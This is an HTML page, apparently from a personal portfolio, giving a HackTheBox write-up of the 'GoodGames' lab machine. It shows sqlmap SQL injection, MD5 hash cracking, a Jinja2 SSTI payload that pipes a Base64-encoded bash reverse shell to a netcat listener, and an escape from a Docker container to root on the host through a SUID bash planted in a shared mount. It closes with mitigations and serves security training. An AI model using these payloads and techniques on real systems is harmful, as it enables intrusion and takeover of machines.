@@ -1,0 +1,189 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <meta name="machine-name" content="GoodGames">
+    <meta name="machine-platform" content="HackTheBox">
+    <meta name="machine-os" content="Linux">
+    <meta name="machine-difficulty" content="Easy">
+    <meta name="machine-date" content="2026-11-02">
+    <meta name="machine-tags" content="nmap, sqlmap, sqli, hashcat, vhost, ssti, jinja2, docker, suid">
+    <meta name="machine-description" content="SQL injection gives the admin hash, SSTI on an internal Flask dashboard gives a container shell, and a shared home mount breaks out to root.">
+    <title>exo-exe // GoodGames</title>
+    <link rel="stylesheet" href="../css/style.css">
+</head>
+<body>
+    <div id="page-transition-overlay"></div>
+
+    <svg width="0" height="0" style="position:absolute" aria-hidden="true" focusable="false">
+        <filter id="torn" x="-4%" y="-4%" width="108%" height="108%">
+            <feTurbulence type="fractalNoise" baseFrequency=".035" numOctaves="3" seed="11" result="n"/>
+            <feDisplacementMap in="SourceGraphic" in2="n" scale="14"/>
+        </filter>
+        <filter id="rough" x="-4%" y="-8%" width="108%" height="116%">
+            <feTurbulence type="fractalNoise" baseFrequency=".09" numOctaves="2" seed="3" result="n"/>
+            <feDisplacementMap in="SourceGraphic" in2="n" scale="3.5"/>
+        </filter>
+    </svg>
+
+    <canvas id="matrix-background" aria-hidden="true"></canvas>
+    <button class="sound" id="sound" type="button" aria-pressed="false">[ sound: off ]</button>
+
+    <header class="header">
+        <div class="container">
+            <a href="../portfolio.html#home" class="logo" id="header-logo">
+                <span class="logo-text"></span><span class="blink-cursor">_</span>
+            </a>
+            <button class="menu-toggle" aria-label="Toggle navigation menu">
+                <span class="hamburger"></span>
+                <span class="hamburger"></span>
+                <span class="hamburger"></span>
+            </button>
+            <nav class="nav">
+                <ul class="nav-list">
+                    <li><a href="../portfolio.html#home" class="nav-link">Home</a></li>
+                    <li><a href="../portfolio.html#about" class="nav-link">About</a></li>
+                    <li><a href="../portfolio.html#projects" class="nav-link">Projects</a></li>
+                    <li><a href="../blog_research.html" class="nav-link">Blog</a></li>
+                    <li><a href="../machines.html" class="nav-link current">Machines</a></li>
+                    <li><a href="../portfolio.html#contact" class="nav-link">Contact</a></li>
+                </ul>
+            </nav>
+        </div>
+    </header>
+
+    <main class="section-padding">
+        <div class="container post-container">
+            <a href="../machines.html" class="post-back">$ cd ../Machines.pwn()</a>
+
+            <article class="flyer post-flyer">
+                <span class="tape a"></span>
+                <span class="tape b"></span>
+
+                <span class="pwned-stamp big">Rooted</span>
+                <header class="post-head">
+                    <h1 class="post-title" data-m="name">GoodGames</h1>
+                    <p class="post-subtitle">SQLi to admin, Jinja2 SSTI into a Docker container, then a shared mount to root on the host</p>
+                    <div class="post-meta">
+                        <p class="stamp" data-m="date">Rooted 2nd November 2026</p>
+                    </div>
+                    <dl class="machine-info">
+                        <div><dt>Platform</dt><dd data-m="platform">HackTheBox</dd></div>
+                        <div><dt>OS</dt><dd data-m="os">Linux</dd></div>
+                        <div><dt>Difficulty</dt><dd data-m="difficulty"><span class="chip diff diff-easy">Easy</span></dd></div>
+                        <div><dt>Tags</dt><dd data-m="tags">nmap, sqlmap, sqli, hashcat, vhost, ssti, jinja2, docker, suid</dd></div>
+                    </dl>
+                </header>
+
+                <div class="post-body">
+                    <h2>Summary</h2>
+                    <p>The login form was injectable, and sqlmap dumped the admin's MD5 hash, which cracked to <code>superadministrator</code>. The same creds opened an internal Flask Volt dashboard vulnerable to Jinja2 SSTI, giving root inside a Docker container. Augustus's home directory was mounted from the host, and the password worked for SSH to the host. A SUID bash created through the shared mount gave root.</p>
+                    <h2>Enumeration</h2>
+                    <p>Full TCP scan:</p>
+                    <pre><code>nmap -sT -sV -sC -p0- -T4 10.129.84.108 -oA GoodGames
+</code></pre>
+                    <img src="../images/machines/goodgames/goodgames-01.webp" alt="GoodGames screenshot 1" loading="lazy">
+                    <p>Only port 80 is open, running Werkzeug 2.0.2 on Python 3.9.2, so the site is a Python Flask application.</p>
+                    <img src="../images/machines/goodgames/goodgames-02.webp" alt="GoodGames screenshot 2" loading="lazy">
+                    <p>Wappalyzer confirms Flask:</p>
+                    <img src="../images/machines/goodgames/goodgames-03.webp" alt="GoodGames screenshot 3" loading="lazy">
+                    <p>Browsing the site turns up <code>/blog</code>, <code>/coming-soon</code>, <code>/login</code> and <code>/profile</code>. The login form posts an email and password to <code>/login</code>.</p>
+                    <h2>Foothold</h2>
+                    <h3>SQL injection in the login</h3>
+                    <p>We capture a login request in Burp and save it to a file:</p>
+                    <img src="../images/machines/goodgames/goodgames-04.webp" alt="GoodGames screenshot 4" loading="lazy">
+                    <img src="../images/machines/goodgames/goodgames-05.webp" alt="GoodGames screenshot 5" loading="lazy">
+                    <p>Then hand it to sqlmap to test every parameter and list the databases:</p>
+                    <pre><code>sqlmap -r login.req --batch --dbs
+</code></pre>
+                    <img src="../images/machines/goodgames/goodgames-06.webp" alt="GoodGames screenshot 6" loading="lazy">
+                    <p>The <code>email</code> parameter is vulnerable to time-based blind and UNION based SQL injection against MySQL. Two databases come back, <code>information_schema</code> and <code>main</code>:</p>
+                    <img src="../images/machines/goodgames/goodgames-07.webp" alt="GoodGames screenshot 7" loading="lazy">
+                    <p>Dumping the <code>user</code> table in <code>main</code> gives the admin account and its password hash:</p>
+                    <pre><code>sqlmap -r login.req --batch -D main -T user --dump
+</code></pre>
+                    <img src="../images/machines/goodgames/goodgames-08.webp" alt="GoodGames screenshot 8" loading="lazy">
+                    <h3>Cracking the hash</h3>
+                    <p>The hash is 32 hex characters, so MD5. Hashcat cracks it with rockyou in seconds:</p>
+                    <pre><code>hashcat -m 0 hash.txt /usr/share/wordlists/rockyou.txt
+</code></pre>
+                    <img src="../images/machines/goodgames/goodgames-09.webp" alt="GoodGames screenshot 9" loading="lazy">
+                    <pre><code>admin@goodgames.htb : superadministrator
+</code></pre>
+                    <p>Logging in as admin adds a settings cog to the top bar. It links to <code>internal-administration.goodgames.htb</code>:</p>
+                    <img src="../images/machines/goodgames/goodgames-10.webp" alt="GoodGames screenshot 10" loading="lazy">
+                    <p>The browser can't resolve it, so we add it to <code>/etc/hosts</code>:</p>
+                    <pre><code>10.129.84.108  goodgames.htb internal-administration.goodgames.htb
+</code></pre>
+                    <img src="../images/machines/goodgames/goodgames-11.webp" alt="GoodGames screenshot 11" loading="lazy">
+                    <p>That vhost is a Flask Volt dashboard with its own login:</p>
+                    <img src="../images/machines/goodgames/goodgames-12.webp" alt="GoodGames screenshot 12" loading="lazy">
+                    <p>The same <code>admin:superadministrator</code> credentials work here too:</p>
+                    <img src="../images/machines/goodgames/goodgames-13.webp" alt="GoodGames screenshot 13" loading="lazy">
+                    <h3>Server-Side Template Injection</h3>
+                    <p>The dashboard is another Flask app, and Flask renders pages with Jinja2 templates. The settings page lets us change our full name, which then gets displayed on the profile. Setting the name to <code>{{ 5 * 5 }}</code> tests whether the input is rendered as a template:</p>
+                    <img src="../images/machines/goodgames/goodgames-14.webp" alt="GoodGames screenshot 14" loading="lazy">
+                    <p>The profile shows <code>25</code> rather than the raw text, so the input is being evaluated. That is Server-Side Template Injection (SSTI):</p>
+                    <img src="../images/machines/goodgames/goodgames-15.webp" alt="GoodGames screenshot 15" loading="lazy">
+                    <p>Jinja2 SSTI can reach Python's <code>os</code> module through the template's globals. We Base64 encode a bash reverse shell to avoid problems with special characters and use it as the payload:</p>
+                    <pre><code>{{config.__class__.__init__.__globals__['os'].popen('echo${IFS}&lt;BASE64_PAYLOAD&gt;${IFS}|base64${IFS}-d|bash').read()}}
+</code></pre>
+                    <img src="../images/machines/goodgames/goodgames-16.webp" alt="GoodGames screenshot 16" loading="lazy">
+                    <p>With a listener running, saving the profile sends us a shell:</p>
+                    <pre><code>nc -lnvp 9001
+</code></pre>
+                    <img src="../images/machines/goodgames/goodgames-17.webp" alt="GoodGames screenshot 17" loading="lazy">
+                    <p>We land as <code>root</code>, but the hostname is a random hex string and the directory holds a <code>Dockerfile</code>. We are root inside a Docker container, not on the host. The <code>.env</code> file in the project only has the app's secret key and local database settings:</p>
+                    <img src="../images/machines/goodgames/goodgames-18.webp" alt="GoodGames screenshot 18" loading="lazy">
+                    <h2>Privilege Escalation</h2>
+                    <h3>Escaping to the host</h3>
+                    <p>Inside the container, <code>/home/augustus</code> exists and holds a <code>user.txt</code>, but there is no <code>augustus</code> in the container's <code>/etc/passwd</code>. That means the directory is mounted in from the host. The container's IP is <code>172.19.0.2</code>, so the Docker host should be on <code>172.19.0.1</code>.</p>
+                    <p>We try SSH to the host as augustus, reusing the password from earlier:</p>
+                    <pre><code>script /dev/null bash
+ssh augustus@172.19.0.1
+</code></pre>
+                    <img src="../images/machines/goodgames/goodgames-19.webp" alt="GoodGames screenshot 19" loading="lazy">
+                    <p>The password works, and the user flag is in augustus's home on the host.</p>
+                    <h3>Abusing the shared mount</h3>
+                    <p>The home directory is shared between the host and the container. Inside the container we are root, so anything we create there can be owned by root and given the SUID bit. The host sees the same file.</p>
+                    <p>As augustus on the host, we copy bash into the home directory and exit back to the container:</p>
+                    <pre><code>cp /bin/bash .
+exit
+</code></pre>
+                    <p>Back in the container as root, we make it owned by root and set the SUID bit:</p>
+                    <pre><code>cd /home/augustus
+chown root:root bash
+chmod 4755 bash
+</code></pre>
+                    <p>Then SSH back to the host and run it with <code>-p</code> so it keeps the elevated privileges:</p>
+                    <pre><code>ssh augustus@172.19.0.1
+./bash -p
+</code></pre>
+                    <img src="../images/machines/goodgames/goodgames-20.webp" alt="GoodGames screenshot 20" loading="lazy">
+                    <p><code>id</code> shows <code>euid=0(root)</code>, so we can read the root flag in <code>/root</code>.</p>
+                    <h2>Flags</h2>
+                    <p>user.txt and root.txt captured (values not published).</p>
+                    <h2>Lessons &amp; Mitigations</h2>
+                    <p>Landing as root and finding a Dockerfile is the signal you're in a container, not done. Mounted host directories are a classic way out, because root in the container controls file ownership and permissions on the host's copy.</p>
+                    <ul>
+                        <li>Use parameterised queries, and store passwords with a slow salted hash rather than MD5.</li>
+                        <li>Never render user input as a template; pass it as data to <code>render_template</code>.</li>
+                        <li>Don't run containers as root with writable host mounts, or mount them <code>nosuid</code>.</li>
+                        <li>Avoid reusing the web admin password for system accounts.</li>
+                    </ul>
+                </div>
+            </article>
+        </div>
+    </main>
+
+    <footer class="footer">
+        <div class="container">
+            <p>&copy; 2025 exo-exe. All rights reserved. // System online.</p>
+            <p class="note-null">0x00 = null byte. End of string.</p>
+        </div>
+    </footer>
+
+    <script src="../js/script.js"></script>
+</body>
+</html>
